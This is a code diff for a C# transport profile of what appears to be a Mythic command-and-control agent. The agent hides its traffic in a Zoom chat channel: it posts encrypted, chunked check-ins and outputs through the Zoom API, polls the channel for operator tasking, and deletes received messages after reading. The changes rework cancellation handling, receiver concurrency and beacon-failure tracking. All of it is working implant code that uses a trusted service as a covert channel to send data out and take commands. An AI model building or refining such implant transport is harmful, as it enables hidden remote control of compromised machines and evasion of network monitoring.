@@ -23,6 +23,7 @@ namespace Agent.Profiles
     // wire only ever carries opaque base64.
     public class ZoomProfile : IProfile
     {
+        public string Name => "zoom";
         public IAgentConfig agentConfig { get; set; }
         public ICryptoManager crypt { get; set; }
         private IMessageManager messageManager { get; set; }
@@ -64,11 +65,13 @@ namespace Agent.Profiles
         private readonly HashSet<string> _processedJobs = new();
         private readonly Queue<string> _processedJobOrder = new();
         private const int MAX_PROCESSED_JOBS = 1000;
+        private readonly object _receiverLock = new();
+        private Task? _receiverTask;
         private int _receiverStarted = 0;
         private int currentAttempt = 0;
         private int maxAttempts = 10;
-        private string? _pendingPayload;
 
+        public bool HasBeaconFailed { get; private set; }
         public event EventHandler<TaskingReceivedArgs>? SetTaskingReceived;
 
         public ZoomProfile(IAgentConfig config, ICryptoManager crypto, ILogger logger, IMessageManager messageManager)
@@ -146,14 +149,14 @@ namespace Agent.Profiles
 
         // ===================== Zoom REST API =====================
 
-        private async Task<string?> GetToken()
+        private async Task<string?> GetToken(CancellationToken ct)
         {
             if (!string.IsNullOrEmpty(_token) && DateTime.UtcNow < _tokenExpiry.AddMinutes(-5))
             {
                 return _token;
             }
 
-            await _tokenLock.WaitAsync(cancellationTokenSource.Token);
+            await _tokenLock.WaitAsync(ct);
             try
             {
                 if (!string.IsNullOrEmpty(_token) && DateTime.UtcNow < _tokenExpiry.AddMinutes(-5))
@@ -170,8 +173,8 @@ namespace Agent.Profiles
                     { "grant_type", "account_credentials" },
                     { "account_id", accountId },
                 });
-                using HttpResponseMessage resp = await _client.SendAsync(req, cancellationTokenSource.Token);
-                string body = await resp.Content.ReadAsStringAsync(cancellationTokenSource.Token);
+                using HttpResponseMessage resp = await _client.SendAsync(req, ct);
+                string body = await resp.Content.ReadAsStringAsync(ct);
                 if (!resp.IsSuccessStatusCode)
                 {
                     this.logger.Debug($"[zoom] OAuth failed: {(int)resp.StatusCode}");
@@ -211,7 +214,7 @@ namespace Agent.Profiles
             return $"{apiBase.TrimEnd('/')}/chat/users/{Uri.EscapeDataString(trimmedUserId)}/messages";
         }
 
-        private async Task<string?> SendChatMessage(string text)
+        private async Task<string?> SendChatMessage(string text, CancellationToken ct)
         {
             string? baseUrl = GetMessagesBaseUrl();
             if (string.IsNullOrEmpty(baseUrl))
@@ -219,7 +222,7 @@ namespace Agent.Profiles
                 return null;
             }
 
-            string? token = await GetToken();
+            string? token = await GetToken(ct);
             if (string.IsNullOrEmpty(token))
             {
                 return null;
@@ -231,12 +234,12 @@ namespace Agent.Profiles
                 WireJson.Serialize(new { message = text, to_channel = channelId }),
                 System.Text.Encoding.UTF8,
                 "application/json");
-            using HttpResponseMessage resp = await _client.SendAsync(req, cancellationTokenSource.Token);
+            using HttpResponseMessage resp = await _client.SendAsync(req, ct);
             if (!resp.IsSuccessStatusCode)
             {
                 return null;
             }
-            string body = await resp.Content.ReadAsStringAsync(cancellationTokenSource.Token);
+            string body = await resp.Content.ReadAsStringAsync(ct);
             try
             {
                 using JsonDocument doc = JsonDocument.Parse(body);
@@ -248,7 +251,7 @@ namespace Agent.Profiles
             }
         }
 
-        private async Task<List<ZoomChatMessage>> ListChatMessages()
+        private async Task<List<ZoomChatMessage>> ListChatMessages(CancellationToken ct)
         {
             List<ZoomChatMessage> result = new();
             string? baseUrl = GetMessagesBaseUrl();
@@ -268,7 +271,7 @@ namespace Agent.Profiles
 
             for (int page = 0; page < MAX_LIST_PAGES; page++)
             {
-                string? token = await GetToken();
+                string? token = await GetToken(ct);
                 if (string.IsNullOrEmpty(token))
                 {
                     break;
@@ -278,7 +281,7 @@ namespace Agent.Profiles
                     ? baseQuery
                     : $"{baseQuery}&next_page_token={Uri.EscapeDataString(nextPageToken)}";
 
-                (bool ok, string? next) = await FetchMessagePageAsync(url, token, result, seenIds);
+                (bool ok, string? next) = await FetchMessagePageAsync(url, token, result, seenIds, ct);
                 if (!ok || string.IsNullOrEmpty(next) || !seenTokens.Add(next))
                 {
                     break;
@@ -294,17 +297,18 @@ namespace Agent.Profiles
             string url,
             string bearerToken,
             List<ZoomChatMessage> target,
-            HashSet<string> seenIds)
+            HashSet<string> seenIds,
+            CancellationToken ct)
         {
             using HttpRequestMessage req = new HttpRequestMessage(HttpMethod.Get, url);
             req.Headers.Authorization = new AuthenticationHeaderValue("Bearer", bearerToken);
-            using HttpResponseMessage resp = await _client.SendAsync(req, cancellationTokenSource.Token);
+            using HttpResponseMessage resp = await _client.SendAsync(req, ct);
             if (!resp.IsSuccessStatusCode)
             {
                 return (false, null);
             }
 
-            string body = await resp.Content.ReadAsStringAsync(cancellationTokenSource.Token);
+            string body = await resp.Content.ReadAsStringAsync(ct);
             try
             {
                 using JsonDocument doc = JsonDocument.Parse(body);
@@ -343,7 +347,7 @@ namespace Agent.Profiles
             }
         }
 
-        private async Task DeleteChatMessage(string id)
+        private async Task DeleteChatMessage(string id, CancellationToken ct)
         {
             try
             {
@@ -353,7 +357,7 @@ namespace Agent.Profiles
                     return;
                 }
 
-                string? token = await GetToken();
+                string? token = await GetToken(ct);
                 if (string.IsNullOrEmpty(token))
                 {
                     return;
@@ -362,7 +366,7 @@ namespace Agent.Profiles
                 string url = $"{baseUrl}/{Uri.EscapeDataString(id)}?to_channel={Uri.EscapeDataString(channelId)}";
                 using HttpRequestMessage req = new HttpRequestMessage(HttpMethod.Delete, url);
                 req.Headers.Authorization = new AuthenticationHeaderValue("Bearer", token);
-                using HttpResponseMessage resp = await _client.SendAsync(req, cancellationTokenSource.Token);
+                using HttpResponseMessage resp = await _client.SendAsync(req, ct);
             }
             catch
             {
@@ -388,7 +392,7 @@ namespace Agent.Profiles
 
         // Posts an encrypted blob to the channel as one or more chunked envelopes
         // addressed from this agent (correlation id) to Mythic.
-        private async Task<bool> PostEncrypted(string direction, string encrypted)
+        private async Task<bool> PostEncrypted(string direction, string encrypted, CancellationToken ct)
         {
             string job = Guid.NewGuid().ToString();
             List<string> chunks = Chunk(encrypted);
@@ -403,7 +407,7 @@ namespace Agent.Profiles
                     n = chunks.Count,
                     d = chunks[seq],
                 });
-                string? sentId = await SendChatMessage(envelope);
+                string? sentId = await SendChatMessage(envelope, ct);
                 if (string.IsNullOrEmpty(sentId))
                 {
                     return false;
@@ -433,26 +437,39 @@ namespace Agent.Profiles
 
         private void EnsureReceiver()
         {
-            if (Interlocked.CompareExchange(ref _receiverStarted, 1, 0) == 0)
+            if (Volatile.Read(ref _receiverStarted) != 0)
             {
-                _ = Task.Run(ReceiveLoop);
+                return;
+            }
+
+            lock (_receiverLock)
+            {
+                if (Interlocked.CompareExchange(ref _receiverStarted, 1, 0) != 0)
+                {
+                    return;
+                }
+
+                // Capture the token now: the loop must observe the CTS it started
+                // with, never a replacement installed by a later StartBeacon.
+                CancellationToken ct = cancellationTokenSource.Token;
+                _receiverTask = Task.Run(() => ReceiveLoop(ct));
             }
         }
 
-        private async Task ReceiveLoop()
+        private async Task ReceiveLoop(CancellationToken ct)
         {
-            while (!cancellationTokenSource.Token.IsCancellationRequested)
+            while (!ct.IsCancellationRequested)
             {
                 try
                 {
-                    await ProcessInbound();
+                    await ProcessInbound(ct);
                 }
                 catch
                 {
                 }
                 try
                 {
-                    await Task.Delay(this.receivePollMs, cancellationTokenSource.Token);
+                    await Task.Delay(this.receivePollMs, ct);
                 }
                 catch
                 {
@@ -461,9 +478,9 @@ namespace Agent.Profiles
             }
         }
 
-        private async Task ProcessInbound()
+        private async Task ProcessInbound(CancellationToken ct)
         {
-            List<ZoomChatMessage> messages = await ListChatMessages();
+            List<ZoomChatMessage> messages = await ListChatMessages(ct);
             // Group SERVER_TO_AGENT envelopes addressed to us, by job id.
             Dictionary<string, JobBucket> jobs = new();
             foreach (var msg in messages)
@@ -516,7 +533,7 @@ namespace Agent.Profiles
                 // burn-after-read
                 foreach (string id in bucket.ids)
                 {
-                    await DeleteChatMessage(id);
+                    await DeleteChatMessage(id, ct);
                 }
 
                 string plain = crypt.Decrypt(encrypted);
@@ -550,7 +567,7 @@ namespace Agent.Profiles
             string encrypted = crypt.Encrypt(JsonSerializer.Serialize(checkin, CheckinJsonContext.Default.Checkin));
             try
             {
-                if (!await PostEncrypted(DIR_AGENT_TO_SERVER, encrypted))
+                if (!await PostEncrypted(DIR_AGENT_TO_SERVER, encrypted, cancellationTokenSource.Token))
                 {
                     return new CheckinResponse() { status = "failed" };
                 }
@@ -578,6 +595,37 @@ namespace Agent.Profiles
         public async Task StartBeacon()
         {
             // Reuse existing CTS so ReceiveLoop stops when StopBeacon() is called.
+            this.HasBeaconFailed = false;
+            this.currentAttempt = 0;
+
+            Task? priorReceiver = null;
+            lock (_receiverLock)
+            {
+                if (this.cancellationTokenSource.IsCancellationRequested)
+                {
+                    // Swap the CTS but remember the old receiver: its loop must fully
+                    // unwind (on its own captured token) before a new one starts, or
+                    // both run concurrently against _processedJobs/_processedJobOrder.
+                    priorReceiver = _receiverTask;
+                    _receiverTask = null;
+                    this.cancellationTokenSource.Dispose();
+                    this.cancellationTokenSource = new CancellationTokenSource();
+                    Interlocked.Exchange(ref _receiverStarted, 0);
+                }
+            }
+
+            if (priorReceiver is not null)
+            {
+                try
+                {
+                    await priorReceiver.ConfigureAwait(false);
+                }
+                catch
+                {
+                }
+            }
+
+            this._checkedIn = true;
             EnsureReceiver();
 
             while (!cancellationTokenSource.Token.IsCancellationRequested)
@@ -599,12 +647,12 @@ namespace Agent.Profiles
 
                 try
                 {
-                    string payload = _pendingPayload ?? messageManager.GetAgentResponseString();
-                    _pendingPayload = payload;
+                    string payload = messageManager.GetPendingOutboundPayload() ?? messageManager.GetAgentResponseString();
+                    messageManager.SetPendingOutboundPayload(payload);
                     string encrypted = crypt.Encrypt(payload);
-                    if (await PostEncrypted(DIR_AGENT_TO_SERVER, encrypted))
+                    if (await PostEncrypted(DIR_AGENT_TO_SERVER, encrypted, cancellationTokenSource.Token))
                     {
-                        _pendingPayload = null;
+                        messageManager.SetPendingOutboundPayload(null);
                         this.currentAttempt = 0;
                     }
                     else
@@ -620,6 +668,7 @@ namespace Agent.Profiles
 
                 if (this.currentAttempt >= this.maxAttempts)
                 {
+                    this.HasBeaconFailed = true;
                     this.cancellationTokenSource.Cancel();
                 }
             }
